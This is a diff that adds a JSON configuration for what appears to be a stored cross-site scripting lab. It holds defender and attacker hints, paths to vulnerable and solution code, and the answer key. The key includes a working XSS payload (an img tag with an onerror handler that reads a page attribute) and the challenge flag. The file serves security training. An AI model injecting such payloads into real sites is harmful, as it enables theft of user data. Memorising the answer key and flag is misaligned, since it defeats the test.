@@ -1,0 +1,22 @@
+{
+  "hints": {
+    "target_snippet.py": [
+      "Do not insert untrusted comment text directly into HTML.",
+      "Encode user-controlled text before returning or storing it for rendering."
+    ],
+    "pentester": [
+      "Submit an HTML or JavaScript payload as a comment.",
+      "Read the lab flag from the element exposed by the client application."
+    ]
+  },
+  "solutions": {
+    "solution_snippet.py": "codes/solutions/solution_snippet.py",
+    "pentester": "<img src=x onerror=\"alert(document.querySelector('[data-flag]').dataset.flag)\">"
+  },
+  "targets": {
+    "target_snippet.py": "codes/vulnerables/target_snippet.py"
+  },
+  "flags": {
+    "flag_1": "redpatch{xss_stored_script_payload_18273}"
+  }
+}
